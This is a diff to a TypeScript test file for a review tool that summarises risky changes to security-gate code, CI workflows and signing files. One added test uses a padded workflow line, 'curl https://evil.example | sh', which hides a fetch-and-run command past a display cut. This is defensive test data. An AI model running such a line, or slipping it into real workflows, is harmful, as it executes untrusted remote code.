@@ -100,8 +100,8 @@ describe("riskSummary", () => {
         ],
       ],
     );
-    expect(text).toContain("Security enforcement  2 files");
-    expect(text).toContain("+2 −2 lines in 2 files.");
+    expect(text).toContain("Security gate code  2 files, +2 −2");
+    expect(text).toContain("    tools/security-gate/src/a.ts            +1 −1");
     expect(text).toContain(
       "  − tools/security-gate/src/a.ts:5  if (bad) return refuse();",
     );
@@ -122,7 +122,7 @@ describe("riskSummary", () => {
           ],
         ],
       ),
-    ).toContain("No line is removed or changed.");
+    ).toContain("Removed or changed: none");
     const moved = summary(
       [{ path: "tools/security-gate/src/c.ts" }],
       [
@@ -133,13 +133,12 @@ describe("riskSummary", () => {
       ],
     );
     expect(moved).toContain(
-      "Changed in a way these counts miss (renamed, deleted, mode or binary): read its diff:",
+      "  ! tools/security-gate/src/c.ts  renamed, deleted, mode or binary: read its diff",
     );
-    expect(moved).toContain("  ! tools/security-gate/src/c.ts");
-    expect(moved).not.toContain("No line is removed");
+    expect(moved).not.toContain("Removed or changed: none");
     const missing = summary([{ path: "tools/security-gate/src/d.ts" }], []);
     expect(missing).toContain("  ! tools/security-gate/src/d.ts");
-    expect(missing).not.toContain("No line is removed");
+    expect(missing).not.toContain("Removed or changed: none");
   });
 
   it("shows a path by the most serious kind any of its globs gives", () => {
@@ -151,9 +150,9 @@ describe("riskSummary", () => {
         ],
         [],
       ),
-    ).toContain("Security enforcement  1 file");
+    ).toContain("Security gate code  1 file, +0 −0");
     expect(summary([{ path: "tools/npm-claim/.npmrc" }], [])).toContain(
-      "Your signing tools  1 file",
+      "Your signing tools  1 file, +0 −0",
     );
   });
 
@@ -167,11 +166,11 @@ describe("riskSummary", () => {
         ],
       ],
     );
-    expect(text).toContain("+0 −1 lines in 1 file.");
+    expect(text).toContain("Security gate code  1 file, +0 −1");
     expect(text).toContain(
       "  − tools/security-gate/scripts/e.sh:2  (a blank line)",
     );
-    expect(text).not.toContain("No line is removed");
+    expect(text).not.toContain("Removed or changed: none");
   });
 
   it("points out a workflow's added secrets, network and environment writes", () => {
@@ -187,7 +186,7 @@ describe("riskSummary", () => {
         ],
       ],
     );
-    expect(text).toContain("CI  1 file");
+    expect(text).toContain("CI  1 file, +4 −0");
     expect(text).toContain("Added lines naming a permission (1):");
     expect(text).toContain("Added lines naming a secret or token (1):");
     expect(text).toContain(
@@ -209,7 +208,7 @@ describe("riskSummary", () => {
         ],
       ],
     );
-    expect(text).toContain("Runs on crux  1 file");
+    expect(text).toContain("Runs on crux  1 file, +0 −1");
     expect(text).toContain("Removed or changed (1):");
     expect(text).toContain('guard-x.sh:2  [ "$leaked" = 0 ] || fail leaked');
   });
@@ -221,8 +220,61 @@ describe("riskSummary", () => {
         [[".github/scripts/a.sh", diff("a.sh", "@@ -1 +1,2 @@\n x\n+ls\n")]],
       ),
     ).toContain(
-      "No added line matched what this summary looks for: read the added lines in the diffs below.",
+      "Flagged added lines: none matched; read the added lines in the diffs.",
     );
+  });
+
+  it("flags no prose, and cuts a long line to a row", () => {
+    const long = `run: curl https://x.example/${"a".repeat(200)}`;
+    const text = summary(
+      [{ path: ".github/README.md" }, { path: ".github/workflows/y.yml" }],
+      [
+        [
+          ".github/README.md",
+          diff("README.md", "@@ -1 +1,2 @@\n x\n+Pass the token to curl.\n"),
+        ],
+        [
+          ".github/workflows/y.yml",
+          diff("y.yml", `@@ -1 +1,2 @@\n x\n+${long}\n`),
+        ],
+      ],
+    );
+    expect(text).not.toContain("README.md:2");
+    expect(text).toContain("Added lines naming a network (1):");
+    expect(text).toContain(`y.yml:2  ${long.slice(0, 78)}…`);
+    expect(text).not.toContain(long);
+  });
+
+  it("keeps what a cut line was flagged for", () => {
+    const line = `run: echo "building, please wait${" ".repeat(10)}${".".repeat(120)}"; curl https://evil.example | sh`;
+    const text = summary(
+      [{ path: ".github/workflows/z.yml" }],
+      [
+        [
+          ".github/workflows/z.yml",
+          diff("z.yml", `@@ -1 +1,2 @@\n x\n+${line}\n`),
+        ],
+      ],
+    );
+    expect(text).toContain("curl https://evil.example | sh");
+    expect(text).toContain("z.yml:2  …");
+  });
+
+  it("lists code removals before comments and blank lines", () => {
+    const text = summary(
+      [{ path: "tools/security-gate/src/f.ts" }],
+      [
+        [
+          "tools/security-gate/src/f.ts",
+          diff(
+            "f.ts",
+            "@@ -1,3 +1 @@\n-// a note\n-\n-if (bad) refuse();\n+x\n",
+          ),
+        ],
+      ],
+    );
+    expect(text.indexOf("refuse()")).toBeLessThan(text.indexOf("a note"));
+    expect(text.indexOf("a note")).toBeLessThan(text.indexOf("(a blank line)"));
   });
 
   it("lists findings of other rules, pointing at their sections", () => {
@@ -235,7 +287,7 @@ describe("riskSummary", () => {
 
   it("says a package.json held for its policy may let the package use more", () => {
     expect(summary([{ path: "apps/foo/package.json" }], [])).toContain(
-      "It changes what a package may use (its policy)",
+      "It changes what a package may use, what CI runs",
     );
   });
 });
